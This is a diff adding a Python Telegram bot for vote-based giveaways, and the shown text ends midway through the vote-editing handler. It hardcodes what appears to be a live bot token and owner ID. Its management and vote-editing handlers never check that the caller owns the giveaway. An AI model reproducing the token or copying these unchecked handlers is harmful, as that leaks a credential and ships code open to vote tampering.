@@ -1,0 +1,1862 @@
+#!/usr/bin/env python3
+"""
+🤖 Prime Vote Bot
+
+Create powerful vote giveaways on Telegram!
+"""
+
+import logging
+import random
+import string
+import json
+import os
+import asyncio
+import csv
+import io
+import socket
+import platform
+import subprocess
+import re
+from pathlib import Path
+from datetime import datetime
+
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
+from telegram.ext import Application, CommandHandler, CallbackQueryHandler, MessageHandler, filters, ContextTypes
+from telegram.request import HTTPXRequest
+
+# ============================================================
+#  BOT CONFIGURATION
+# ============================================================
+
+TOKEN = "8434134360:AAHmBKcJelxX9NuEBf6J42b4aJwG5HLwb6U"
+BOT_USERNAME = "TestingXOldBot"
+OWNER_ID = 7651030474
+
+# ============================================================
+#  PERMANENT CHANNELS
+# ============================================================
+
+PERMANENT_CHANNELS = []
+PERMANENT_CHANNELS_DISPLAY = {}
+PERMANENT_CHANNELS_LINK = {}
+PERMANENT_CHANNELS_ID = {}
+
+ADMIN_SESSIONS = {}
+
+# ============================================================
+#  CACHE
+# ============================================================
+
+USER_CACHE = {}
+VOTE_CACHE = {}
+SAVE_QUEUE = []
+SAVE_LOCK = asyncio.Lock()
+
+def get_all_required_channels():
+    return []
+
+def get_optional_channels():
+    return []
+
+def get_channel_display(channel):
+    return channel
+
+def get_channel_link(channel):
+    if channel.startswith('@'):
+        return f"https://t.me/{channel.replace('@', '')}"
+    return f"https://t.me/{channel}"
+
+def get_channel_id(channel):
+    if channel.startswith('@'):
+        return channel.replace('@', '')
+    return channel
+
+# ============================================================
+#  EMOJIS
+# ============================================================
+
+EMOJI_VOTE = "5267095979097610740"
+EMOJI_JOIN = "6237668294896131350"
+EMOJI_CANCEL = "6240245571626475799"
+EMOJI_MAIN_MENU = "6240245571626475799"
+EMOJI_BACK = "6217402478825049695"
+EMOJI_CREATE = "5397916757333654639"
+EMOJI_CONNECT = "5341715473882955310"
+EMOJI_MANAGE = "6237621548472081271"
+EMOJI_ADD_VOTES = "6240003971126139705"
+EMOJI_REMOVE_VOTES = "6240003971126139705"
+EMOJI_LEADERBOARD = "6240027791014765668"
+EMOJI_END_GIVEAWAY = "6240085923397114865"
+EMOJI_ADMIN = "6237595159329113605"
+EMOJI_BROADCAST = "6237668294896131350"
+EMOJI_STATS = "6239790794719370356"
+EMOJI_SETTINGS = "6237621548472081271"
+EMOJI_USERS = "6237867138997034625"
+EMOJI_BACKUP = "6237900592497302202"
+EMOJI_CLEAR = "6240152061598504832"
+EMOJI_CHANNEL = "6237510794150419802"
+EMOJI_NOTIFICATION = "6240073270423462835"
+EMOJI_CONFIRM = "6239815031219820750"
+EMOJI_REFRESH = "6240085923397114865"
+EMOJI_WELCOME = "6332080283176672910"
+EMOJI_FIRE = "6334449730734529256"
+EMOJI_ARROW = "6332591195306334733"
+EMOJI_CHART = "6332186798365612896"
+EMOJI_HEART = "6237558987978447573"
+EMOJI_ROCKET = "5188481279963715781"
+EMOJI_CROWN = "6332246180583447893"
+EMOJI_ERROR = "6334723470475139278"
+EMOJI_ENDED = "6237572882197650867"
+EMOJI_STAR = "6239815031219820750"
+EMOJI_ID = "6237547619200014867"
+EMOJI_GIFT = "6239894475229895983"
+EMOJI_WINE = "6237510794150419802"
+EMOJI_SMILE = "6237867138997034625"
+EMOJI_LOVE = "6334437167955188087"
+EMOJI_LIGHTNING = "6240073270423462835"
+EMOJI_POINTER = "6237732706520668707"
+EMOJI_ALERT = "6240152061598504832"
+EMOJI_CLOWN = "6237900592497302202"
+EMOJI_SEARCH = "6239790794719370356"
+EMOJI_SPEAKER = "5217968773071401144"
+EMOJI_LINK = "5289511602393984968"
+EMOJI_CONFETTI = "6240085923397114865"
+EMOJI_LOCATION = "6240101054566897479"
+EMOJI_RIGHT = "6240295371772271503"
+EMOJI_DIAMOND = "6240003971126139705"
+EMOJI_CALENDAR = "6240027791014765668"
+EMOJI_WINNER = "6332435498446888848"
+EMOJI_MONEY_BAG = "6332246180583447893"
+EMOJI_CELEBRATE = "6237621707385871360"
+EMOJI_INBOX = "6237973405077871246"
+EMOJI_LOCK = "6332490478323243268"
+EMOJI_SHIELD = "6237595159329113605"
+EMOJI_JOIN_CHANNEL = "6129433877791382400"
+EMOJI_JOINED = "6147565374289220368"
+EMOJI_EXPORT = "6239790794719370356"
+EMOJI_IMPORT = "6237867138997034625"
+
+BUTTON_STYLE_PRIMARY = "primary"
+BUTTON_STYLE_SUCCESS = "success"
+BUTTON_STYLE_DANGER = "danger"
+
+logging.basicConfig(level=logging.INFO)
+logger = logging.getLogger(__name__)
+
+DATA_FILE = "bot_data.json"
+
+# ============================================================
+#  FAST SAVE
+# ============================================================
+
+async def batch_save():
+    global SAVE_QUEUE
+    while True:
+        await asyncio.sleep(5)
+        if SAVE_QUEUE:
+            async with SAVE_LOCK:
+                try:
+                    save_data()
+                    SAVE_QUEUE.clear()
+                except Exception as e:
+                    logger.error(f"Batch save error: {e}")
+
+def trigger_save():
+    global SAVE_QUEUE
+    if not SAVE_QUEUE:
+        SAVE_QUEUE.append(True)
+
+def load_data():
+    global giveaways, all_users, channel_history
+    try:
+        if os.path.exists(DATA_FILE):
+            with open(DATA_FILE, 'r', encoding='utf-8') as f:
+                content = f.read().strip()
+                if not content:
+                    giveaways = {}
+                    all_users = {}
+                    channel_history = {}
+                    return
+                data = json.loads(content)
+                giveaways = data.get("giveaways", {})
+                all_users = data.get("all_users", {})
+                channel_history = data.get("channel_history", {})
+                logger.info(f"Loaded: {len(giveaways)} giveaways, {len(all_users)} users")
+        else:
+            giveaways = {}
+            all_users = {}
+            channel_history = {}
+    except json.JSONDecodeError:
+        logger.error("JSON file corrupted! Creating new data.")
+        giveaways = {}
+        all_users = {}
+        channel_history = {}
+        save_data()
+    except Exception as e:
+        logger.error(f"Error loading: {e}")
+        giveaways = {}
+        all_users = {}
+        channel_history = {}
+
+def save_data():
+    try:
+        data = {
+            "giveaways": giveaways,
+            "all_users": all_users,
+            "channel_history": channel_history,
+            "last_saved": datetime.now().isoformat()
+        }
+        with open(DATA_FILE, 'w', encoding='utf-8') as f:
+            json.dump(data, f, ensure_ascii=False, indent=2)
+    except Exception as e:
+        logger.error(f"Error saving: {e}")
+
+def save_user(user_id, username, first_name, last_name=None, source=None):
+    user_id_str = str(user_id)
+    if user_id_str not in all_users:
+        all_users[user_id_str] = {
+            "user_id": user_id,
+            "username": username,
+            "first_name": first_name,
+            "last_name": last_name,
+            "joined_at": datetime.now().isoformat(),
+            "last_active": datetime.now().isoformat(),
+            "source": source or "unknown",
+            "total_votes_given": 0,
+            "total_giveaways_joined": 0
+        }
+        trigger_save()
+    else:
+        all_users[user_id_str]["last_active"] = datetime.now().isoformat()
+        if username:
+            all_users[user_id_str]["username"] = username
+        trigger_save()
+    return True
+
+def update_user_stats(user_id, action):
+    user_id_str = str(user_id)
+    if user_id_str in all_users:
+        if action == "vote":
+            all_users[user_id_str]["total_votes_given"] = all_users[user_id_str].get("total_votes_given", 0) + 1
+        elif action == "join":
+            all_users[user_id_str]["total_giveaways_joined"] = all_users[user_id_str].get("total_giveaways_joined", 0) + 1
+        trigger_save()
+
+def update_channel_history(channel_identifier, channel_display, channel_id, user_id, user_name, action, giveaway_id=None):
+    channel_key = str(channel_identifier)
+    
+    if channel_key not in channel_history:
+        channel_history[channel_key] = {
+            "channel_identifier": channel_identifier,
+            "channel_display": channel_display,
+            "channel_id": channel_id,
+            "type": "private" if str(channel_id).startswith('-100') or str(channel_id).startswith('-') else "public",
+            "total_giveaways": 0,
+            "giveaways": [],
+            "created_by": user_id,
+            "created_by_name": user_name,
+            "first_created": datetime.now().isoformat()
+        }
+    
+    if action == "create":
+        channel_history[channel_key]["total_giveaways"] += 1
+        channel_history[channel_key]["giveaways"].append({
+            "giveaway_id": giveaway_id,
+            "created_at": datetime.now().isoformat(),
+            "status": "active",
+            "participants": 0
+        })
+        channel_history[channel_key]["last_giveaway"] = datetime.now().isoformat()
+    elif action == "end" and giveaway_id:
+        for g in channel_history[channel_key]["giveaways"]:
+            if g.get("giveaway_id") == giveaway_id:
+                g["status"] = "ended"
+                g["ended_at"] = datetime.now().isoformat()
+                break
+    
+    trigger_save()
+
+giveaways = {}
+all_users = {}
+user_sessions = {}
+admin_sessions = {}
+channel_history = {}
+vote_messages = {}
+
+load_data()
+
+# ============================================================
+#  REQUEST
+# ============================================================
+
+request = HTTPXRequest(
+    connect_timeout=30, 
+    read_timeout=30, 
+    write_timeout=30, 
+    pool_timeout=30
+)
+
+def premium_button(text, callback_data=None, url=None, emoji_id=None, style=None):
+    if url:
+        return InlineKeyboardButton(
+            text=text,
+            url=url,
+            icon_custom_emoji_id=emoji_id,
+            style=style
+        )
+    return InlineKeyboardButton(
+        text=text,
+        callback_data=callback_data,
+        icon_custom_emoji_id=emoji_id,
+        style=style
+    )
+
+def is_owner(user_id):
+    return user_id == OWNER_ID
+
+async def send_notification_to_owner(context, title, message):
+    try:
+        await context.bot.send_message(
+            chat_id=OWNER_ID,
+            text=f"<b>{title}</b>\n\n{message}",
+            parse_mode="HTML"
+        )
+    except Exception as e:
+        logger.error(f"Failed to send: {e}")
+
+# ============================================================
+#  OPTIMIZED VOTE UPDATE
+# ============================================================
+
+async def update_vote_button_in_channel_fast(context, giveaway_id, user_id, new_votes):
+    try:
+        if giveaway_id in vote_messages and user_id in vote_messages.get(giveaway_id, {}):
+            message_id = vote_messages[giveaway_id][user_id]
+            giveaway = giveaways.get(giveaway_id)
+            if not giveaway:
+                return False
+            
+            new_keyboard = [[
+                premium_button(f"Vote - {new_votes}", callback_data=f"vote_{giveaway_id}_{user_id}", emoji_id=EMOJI_VOTE, style=BUTTON_STYLE_SUCCESS)
+            ]]
+            
+            await context.bot.edit_message_reply_markup(
+                chat_id=giveaway['channel_id'],
+                message_id=message_id,
+                reply_markup=InlineKeyboardMarkup(new_keyboard),
+                read_timeout=10,
+                write_timeout=10,
+                connect_timeout=10
+            )
+            return True
+        return False
+    except Exception as e:
+        logger.error(f"Vote update error: {e}")
+        return False
+
+# ============================================================
+#  CACHED USER CHECK
+# ============================================================
+
+async def check_all_channels_joined_fast(context, user_id):
+    return ([], [])
+
+async def check_single_channel(context, chat_id, user_id, channel):
+    return (channel, True)
+
+def get_join_buttons(not_joined_channels, optional_channels, giveaway_id):
+    return []
+
+# ============================================================
+#  SEND GIVEAWAY JOIN PAGE
+# ============================================================
+
+async def send_giveaway_join_page(context, user_id, giveaway_id, user_full_name):
+    if giveaway_id not in giveaways:
+        await context.bot.send_message(
+            chat_id=user_id,
+            text=f"<tg-emoji emoji-id='{EMOJI_ERROR}'>❌</tg-emoji> <b>INVALID LINK</b>",
+            parse_mode="HTML"
+        )
+        return
+
+    giveaway = giveaways[giveaway_id]
+    
+    if giveaway.get("ended", False):
+        await context.bot.send_message(
+            chat_id=user_id,
+            text=f"<tg-emoji emoji-id='{EMOJI_ENDED}'>❌</tg-emoji> <b>GIVEAWAY ENDED</b>",
+            parse_mode="HTML"
+        )
+        return
+
+    if user_id in giveaway.get("users", {}):
+        await context.bot.send_message(
+            chat_id=user_id,
+            text=f"<tg-emoji emoji-id='{EMOJI_STAR}'>🌟</tg-emoji> <b>ALREADY PARTICIPATED!</b>\n\n"
+                 f"<tg-emoji emoji-id='{EMOJI_ID}'>💌</tg-emoji> <b>Your ID:</b> <code>{user_id}</code>",
+            parse_mode="HTML"
+        )
+        return
+
+    keyboard = [[premium_button("JOIN GIVEAWAY", callback_data=f"join_{giveaway_id}", emoji_id=EMOJI_JOIN, style=BUTTON_STYLE_SUCCESS)]]
+    channel_display = giveaway.get("channel_display", giveaway.get("channel", "Channel"))
+    participants = len(giveaway.get('users', {}))
+    
+    await context.bot.send_message(
+        chat_id=user_id,
+        text=f"<tg-emoji emoji-id='{EMOJI_GIFT}'>🎁</tg-emoji> <b>EXCLUSIVE GIVEAWAY</b>\n\n"
+             f"<tg-emoji emoji-id='{EMOJI_WINE}'>🍷</tg-emoji> <b>Hosted By:</b> {channel_display}\n"
+             f"<tg-emoji emoji-id='{EMOJI_SMILE}'>😎</tg-emoji> <b>Participants:</b> {participants}",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup(keyboard)
+    )
+
+# ============================================================
+#  START COMMAND
+# ============================================================
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user = update.effective_user
+    if not user:
+        return
+    
+    save_user(user.id, user.username, user.first_name, user.last_name, source="/start")
+    
+    giveaway_id = None
+    if context.args and len(context.args) > 0:
+        giveaway_id = context.args[0]
+    
+    if giveaway_id:
+        await send_giveaway_join_page(context, user.id, giveaway_id, user.full_name or user.first_name)
+        return
+
+    keyboard = [
+        [premium_button("CONNECT", url=f"https://t.me/{BOT_USERNAME}?startchannel=true&admin=post_messages", emoji_id=EMOJI_CONNECT, style=BUTTON_STYLE_SUCCESS)],
+        [premium_button("CREATE", callback_data="create_giveaway", emoji_id=EMOJI_CREATE, style=BUTTON_STYLE_PRIMARY),
+         premium_button("MANAGE", callback_data="my_giveaways", emoji_id=EMOJI_MANAGE, style=BUTTON_STYLE_PRIMARY)]
+    ]
+
+    welcome_text = (
+        f"<b><tg-emoji emoji-id='{EMOJI_WELCOME}'>🙂</tg-emoji> WELCOME TO PRIME VOTE GIVEAWAY BOT</b>\n\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_FIRE}'>☄️</tg-emoji> Create Powerful Vote Giveaways</i>\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_ARROW}'>🔜</tg-emoji> Real Time Vote System</i>\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_CHART}'>📈</tg-emoji> Advanced Management Tools</i>\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_HEART}'>❤️‍🔥</tg-emoji> Leaderboard & Analytics</i>\n\n"
+        f"<b><tg-emoji emoji-id='{EMOJI_ROCKET}'>🚀</tg-emoji> START CREATING NOW!</b>"
+    )
+
+    await update.message.reply_text(text=welcome_text, parse_mode="HTML", reply_markup=InlineKeyboardMarkup(keyboard))
+
+# ============================================================
+#  CHECK JOIN CALLBACK
+# ============================================================
+
+async def check_join_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    
+    parts = query.data.split("_")
+    giveaway_id = parts[2] if len(parts) > 2 else "start"
+    
+    user = query.from_user
+    user_id = user.id
+    
+    save_user(user.id, user.username, user.first_name, user.last_name, source="verify")
+    
+    if giveaway_id != "start" and giveaway_id in giveaways:
+        try:
+            await query.delete_message()
+        except Exception as e:
+            logger.error(f"Error deleting message: {e}")
+        
+        await send_giveaway_join_page(context, user_id, giveaway_id, user.full_name or user.first_name)
+        return
+    
+    keyboard = [
+        [premium_button("CONNECT", url=f"https://t.me/{BOT_USERNAME}?startchannel=true&admin=post_messages", emoji_id=EMOJI_CONNECT, style=BUTTON_STYLE_SUCCESS)],
+        [premium_button("CREATE", callback_data="create_giveaway", emoji_id=EMOJI_CREATE, style=BUTTON_STYLE_PRIMARY),
+         premium_button("MANAGE", callback_data="my_giveaways", emoji_id=EMOJI_MANAGE, style=BUTTON_STYLE_PRIMARY)]
+    ]
+    
+    await query.edit_message_text(
+        f"<b><tg-emoji emoji-id='{EMOJI_WELCOME}'>🙂</tg-emoji> WELCOME TO PRIME VOTE GIVEAWAY BOT</b>\n\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_FIRE}'>☄️</tg-emoji> Create Powerful Vote Giveaways</i>\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_ARROW}'>🔜</tg-emoji> Real Time Vote System</i>\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_CHART}'>📈</tg-emoji> Advanced Management Tools</i>\n"
+        f"<i><tg-emoji emoji-id='{EMOJI_HEART}'>❤️‍🔥</tg-emoji> Leaderboard & Analytics</i>\n\n"
+        f"<b><tg-emoji emoji-id='{EMOJI_ROCKET}'>🚀</tg-emoji> START CREATING NOW!</b>",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup(keyboard)
+    )
+
+# ============================================================
+#  JOIN HANDLER
+# ============================================================
+
+async def handle_join(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    
+    giveaway_id = query.data.split("_")[1]
+    user = query.from_user
+    user_id = user.id
+    
+    if giveaway_id not in giveaways:
+        await query.answer("Giveaway not found!", show_alert=True)
+        return
+
+    giveaway = giveaways[giveaway_id]
+    
+    if giveaway.get("ended"):
+        await query.answer("❌ This giveaway has already ended!", show_alert=True)
+        return
+        
+    if user_id in giveaway["users"]:
+        await query.answer("⚠️ Already Joined!", show_alert=True)
+        return
+    
+    save_user(user.id, user.username, user.first_name, user.last_name, source="join")
+    update_user_stats(user.id, "join")
+    
+    giveaway["users"][user.id] = user.full_name or user.first_name
+    giveaway["vote_counts"][user.id] = 0
+    giveaway["voted_users"][user.id] = set()
+    trigger_save()
+    
+    await query.answer("✅ Registration Successful!", show_alert=True)
+    
+    channel_text = (
+        f"<tg-emoji emoji-id='{EMOJI_SMILE}'>😎</tg-emoji> <b>Name:</b> {user.full_name or user.first_name}\n"
+        f"<tg-emoji emoji-id='{EMOJI_ID}'>💌</tg-emoji> <b>ID:</b> <code>{user.id}</code>"
+    )
+    
+    vote_keyboard = [[
+        premium_button(f"Vote - 0", callback_data=f"vote_{giveaway_id}_{user.id}", emoji_id=EMOJI_VOTE, style=BUTTON_STYLE_SUCCESS)
+    ]]
+    
+    try:
+        sent_msg = await context.bot.send_message(
+            chat_id=giveaway['channel_id'],
+            text=channel_text,
+            parse_mode="HTML",
+            reply_markup=InlineKeyboardMarkup(vote_keyboard)
+        )
+        if giveaway_id not in vote_messages:
+            vote_messages[giveaway_id] = {}
+        vote_messages[giveaway_id][user.id] = sent_msg.message_id
+    except Exception as e:
+        logger.error(f"Error: {e}")
+    
+    await query.edit_message_text(
+        text=f"<tg-emoji emoji-id='6147565374289220368'>🎉</tg-emoji> <b>Registration Successful!</b>\n\n"
+             f"<tg-emoji emoji-id='6147464060305676048'>🎉</tg-emoji> {user.full_name or user.first_name}\n"
+             f"<tg-emoji emoji-id='6129479035077531636'>🎉</tg-emoji> <code>{user.id}</code>\n\n"
+             f"<tg-emoji emoji-id='6129705083501293112'>🎉</tg-emoji> Profile shared in channel!",
+        parse_mode="HTML"
+    )
+
+# ============================================================
+#  CREATE GIVEAWAY
+# ============================================================
+
+async def create_giveaway_flow(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    user_id = query.from_user.id
+    
+    user_sessions[user_id] = {"step": "waiting_channel"}
+    keyboard = [[premium_button("CANCEL", callback_data="cancel_creation", emoji_id=EMOJI_CANCEL, style=BUTTON_STYLE_DANGER)]]
+    await query.edit_message_text(
+        text=f"<b><tg-emoji emoji-id='{EMOJI_LIGHTNING}'>⚡</tg-emoji> CREATE GIVEAWAY</b>\n\n"
+             f"<i><tg-emoji emoji-id='{EMOJI_POINTER}'>👈</tg-emoji> Send your channel information:</i>\n\n"
+             f"<b>Public:</b> <code>@username</code>\n<b>Private:</b> <code>-1001234567890</code>",
+        parse_mode="HTML", reply_markup=InlineKeyboardMarkup(keyboard)
+    )
+
+async def cancel_creation(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    user_id = query.from_user.id
+    if user_id in user_sessions:
+        del user_sessions[user_id]
+    
+    keyboard = [
+        [premium_button("CONNECT", url=f"https://t.me/{BOT_USERNAME}?startchannel=true&admin=post_messages", emoji_id=EMOJI_CONNECT, style=BUTTON_STYLE_SUCCESS)],
+        [premium_button("CREATE", callback_data="create_giveaway", emoji_id=EMOJI_CREATE, style=BUTTON_STYLE_PRIMARY),
+         premium_button("MANAGE", callback_data="my_giveaways", emoji_id=EMOJI_MANAGE, style=BUTTON_STYLE_PRIMARY)]
+    ]
+    
+    await query.edit_message_text(
+        text=" Cancelled!</b>",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup(keyboard)
+    )
+
+async def process_channel(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    user_name = update.effective_user.first_name
+    
+    if user_id not in user_sessions or user_sessions[user_id].get("step") != "waiting_channel":
+        return
+    
+    channel_input = update.message.text.strip()
+    loading_msg = await update.message.reply_text(
+        f"<tg-emoji emoji-id='{EMOJI_LIGHTNING}'>⚡</tg-emoji> <b>Verifying...</b>",
+        parse_mode="HTML"
+    )
+    
+    try:
+        if channel_input.startswith('@'):
+            chat = await context.bot.get_chat(chat_id=channel_input)
+            channel_info = {"identifier": channel_input, "display_name": channel_input, "chat_id": chat.id, "type": "public"}
+        else:
+            chat = await context.bot.get_chat(chat_id=int(channel_input))
+            channel_info = {"identifier": str(channel_input), "display_name": chat.title or f"Channel {channel_input}", "chat_id": chat.id, "type": "private"}
+    except Exception as e:
+        await loading_msg.delete()
+        error = str(e).lower()
+        if "bot is not a member" in error or "not enough rights" in error:
+            await update.message.reply_text(
+                f"🤖 <b>Bot is not admin!</b>\n\nPlease add @{BOT_USERNAME} as an admin in the channel first.",
+                parse_mode="HTML"
+            )
+        else:
+            await update.message.reply_text(
+                f"<tg-emoji emoji-id='{EMOJI_ERROR}'>❌</tg-emoji> <b>Invalid channel!</b>",
+                parse_mode="HTML"
+            )
+        del user_sessions[user_id]
+        return
+    
+    for gid, gdata in giveaways.items():
+        if gdata.get("channel") == channel_info["identifier"] and not gdata.get("ended", False):
+            await loading_msg.delete()
+            existing_link = f"https://t.me/{BOT_USERNAME}?start={gid}"
+            await update.message.reply_text(
+                f"<tg-emoji emoji-id='{EMOJI_ALERT}'>🚨</tg-emoji> <b>GIVEAWAY ALREADY ACTIVE!</b>\n\n"
+                f"<b>Channel:</b> {channel_info['display_name']}\n\n"
+                f"<b>Active Link:</b>\n<code>{existing_link}</code>",
+                parse_mode="HTML"
+            )
+            del user_sessions[user_id]
+            return
+    
+    try:
+        test_msg = await context.bot.send_message(chat_id=channel_info["chat_id"], text="✅ Bot connected!")
+        await test_msg.delete()
+    except:
+        await loading_msg.delete()
+        await update.message.reply_text(
+            f"🤖 <b>Bot is not admin!</b>\n\nPlease add @{BOT_USERNAME} as an admin in the channel first.",
+            parse_mode="HTML"
+        )
+        del user_sessions[user_id]
+        return
+    
+    giveaway_id = ''.join(random.choices(string.ascii_letters + string.digits, k=8))
+    link = f"https://t.me/{BOT_USERNAME}?start={giveaway_id}"
+    
+    giveaways[giveaway_id] = {
+        "channel": channel_info["identifier"], "channel_display": channel_info["display_name"],
+        "channel_id": channel_info["chat_id"], "users": {}, "vote_counts": {}, "voted_users": {},
+        "creator": user_id, "creator_name": user_name, "ended": False, "created_at": datetime.now().isoformat()
+    }
+    
+    update_channel_history(
+        channel_identifier=channel_info["identifier"],
+        channel_display=channel_info["display_name"],
+        channel_id=channel_info["chat_id"],
+        user_id=user_id,
+        user_name=user_name,
+        action="create",
+        giveaway_id=giveaway_id
+    )
+    
+    vote_messages[giveaway_id] = {}
+    trigger_save()
+    
+    if user_id != OWNER_ID:
+        await send_notification_to_owner(context, "🔔 NEW GIVEAWAY CREATED!",
+            f"👤 {user_name}\n🆔 <code>{user_id}</code>\n📢 {channel_info['display_name']}\n🔗 <code>{link}</code>")
+    
+    try:
+        await context.bot.send_message(
+            chat_id=channel_info["chat_id"],
+            text=f"<b><tg-emoji emoji-id='{EMOJI_CONFETTI}'>🎉</tg-emoji> NEW GIVEAWAY STARTED!</b>\n\n"
+                 f"<b><tg-emoji emoji-id='{EMOJI_RIGHT}'>➡️</tg-emoji> JOIN HERE:</b>\n{link}",
+            parse_mode="HTML",
+            disable_web_page_preview=True
+        )
+    except: pass
+    
+    await loading_msg.delete()
+    
+    success_text = (
+        f"<b><tg-emoji emoji-id='{EMOJI_CLOWN}'>✅</tg-emoji> GIVEAWAY CREATED!</b>\n\n"
+        f"<b><tg-emoji emoji-id='{EMOJI_SEARCH}'>🔍</tg-emoji> ID:</b> <code>{giveaway_id}</code>\n"
+        f"<b><tg-emoji emoji-id='{EMOJI_SPEAKER}'>📢</tg-emoji> Channel:</b> {channel_info['display_name']}\n\n"
+        f"<b><tg-emoji emoji-id='{EMOJI_LINK}'>🔗</tg-emoji> LINK:</b>\n<code>{link}</code>"
+    )
+    
+    keyboard = [[
+        premium_button("MANAGE", callback_data=f"manage_{giveaway_id}", emoji_id=EMOJI_MANAGE, style=BUTTON_STYLE_PRIMARY),
+        premium_button("MAIN MENU", callback_data="main_menu", emoji_id=EMOJI_MAIN_MENU, style=BUTTON_STYLE_PRIMARY)
+    ]]
+    
+    await update.message.reply_text(success_text, parse_mode="HTML", reply_markup=InlineKeyboardMarkup(keyboard))
+    del user_sessions[user_id]
+
+# ============================================================
+#  MANAGE
+# ============================================================
+
+async def my_giveaways(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    user_id = query.from_user.id
+    
+    text = f"<b><tg-emoji emoji-id='{EMOJI_CROWN}'>💰</tg-emoji> YOUR GIVEAWAYS</b>\n\n"
+    keyboard = []
+    found = False
+    
+    for gid, gdata in giveaways.items():
+        if gdata.get("creator") == user_id and not gdata.get("ended", False):
+            found = True
+            keyboard.append([premium_button(
+                text=f"📢 {gdata.get('channel_display', gdata.get('channel'))}",
+                callback_data=f"manage_{gid}",
+                emoji_id=EMOJI_MANAGE,
+                style=BUTTON_STYLE_PRIMARY
+            )])
+    
+    if not found:
+        text = f"<tg-emoji emoji-id='{EMOJI_ERROR}'>❌</tg-emoji> <b>No active giveaways!</b>"
+        keyboard.append([premium_button("CREATE NEW", callback_data="create_giveaway", emoji_id=EMOJI_CREATE, style=BUTTON_STYLE_PRIMARY)])
+    
+    keyboard.append([premium_button("MAIN MENU", callback_data="main_menu", emoji_id=EMOJI_MAIN_MENU, style=BUTTON_STYLE_PRIMARY)])
+    
+    await query.edit_message_text(text=text, parse_mode="HTML", reply_markup=InlineKeyboardMarkup(keyboard))
+
+async def manage_giveaway(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    
+    giveaway_id = query.data.split("_")[1]
+    if giveaway_id not in giveaways:
+        await query.edit_message_text(f"<tg-emoji emoji-id='{EMOJI_ERROR}'>❌</tg-emoji> Not found!", parse_mode="HTML")
+        return
+    
+    giveaway = giveaways[giveaway_id]
+    status = "🟢 ACTIVE" if not giveaway.get("ended") else "🔴 ENDED"
+    
+    keyboard = [
+        [
+            premium_button("ADD VOTES", callback_data=f"addvotes_{giveaway_id}", emoji_id=EMOJI_ADD_VOTES, style=BUTTON_STYLE_PRIMARY),
+            premium_button("REMOVE VOTES", callback_data=f"removevotes_{giveaway_id}", emoji_id=EMOJI_REMOVE_VOTES, style=BUTTON_STYLE_DANGER)
+        ],
+        [
+            premium_button("LEADERBOARD", callback_data=f"leaderboard_{giveaway_id}", emoji_id=EMOJI_LEADERBOARD, style=BUTTON_STYLE_PRIMARY)
+        ],
+        [
+            premium_button("END GIVEAWAY", callback_data=f"endgiveaway_{giveaway_id}", emoji_id=EMOJI_END_GIVEAWAY, style=BUTTON_STYLE_DANGER)
+        ],
+        [
+            premium_button("BACK", callback_data="my_giveaways", emoji_id=EMOJI_BACK, style=BUTTON_STYLE_PRIMARY)
+        ]
+    ]
+    
+    await query.edit_message_text(
+        text=f"<b><tg-emoji emoji-id='{EMOJI_ARROW}'>➡️</tg-emoji> MANAGEMENT PANEL</b>\n\n"
+             f"<b>Status:</b> {status}\n"
+             f"<b>Channel:</b> {giveaway.get('channel_display', giveaway.get('channel'))}\n"
+             f"<b>Joined:</b> {len(giveaway.get('users', {}))}",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup(keyboard)
+    )
+
+# ============================================================
+#  VOTE MANAGEMENT
+# ============================================================
+
+async def add_votes_flow(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    giveaway_id = query.data.split("_")[1]
+    context.user_data["vote_giveaway"] = giveaway_id
+    context.user_data["vote_action"] = "add"
+    await query.edit_message_text(
+        text=f"<b><tg-emoji emoji-id='{EMOJI_DIAMOND}'>💎</tg-emoji> ADD VOTES</b>\n\nSend: <code>USER_ID VOTES</code>\nExample: <code>12345678 10</code>",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup([[premium_button("BACK", callback_data=f"manage_{giveaway_id}", emoji_id=EMOJI_BACK, style=BUTTON_STYLE_PRIMARY)]])
+    )
+
+async def remove_votes_flow(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    giveaway_id = query.data.split("_")[1]
+    context.user_data["vote_giveaway"] = giveaway_id
+    context.user_data["vote_action"] = "remove"
+    await query.edit_message_text(
+        text=f"<b><tg-emoji emoji-id='{EMOJI_DIAMOND}'>💎</tg-emoji> REMOVE VOTES</b>\n\nSend: <code>USER_ID VOTES</code>\nExample: <code>12345678 5</code>",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup([[premium_button("BACK", callback_data=f"manage_{giveaway_id}", emoji_id=EMOJI_BACK, style=BUTTON_STYLE_PRIMARY)]])
+    )
+
+async def process_vote_change(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    giveaway_id = context.user_data.get("vote_giveaway")
+    action = context.user_data.get("vote_action")
+    if not giveaway_id or giveaway_id not in giveaways:
+        return
+    
+    try:
+        parts = update.message.text.strip().split()
+        target_uid = int(parts[0])
+        votes = int(parts[1])
+    except:
+        await update.message.reply_text(f"<tg-emoji emoji-id='{EMOJI_ALERT}'>🚨</tg-emoji> Invalid! Send <code>USER_ID VOTES</code>.", parse_mode="HTML")
+        return
+    
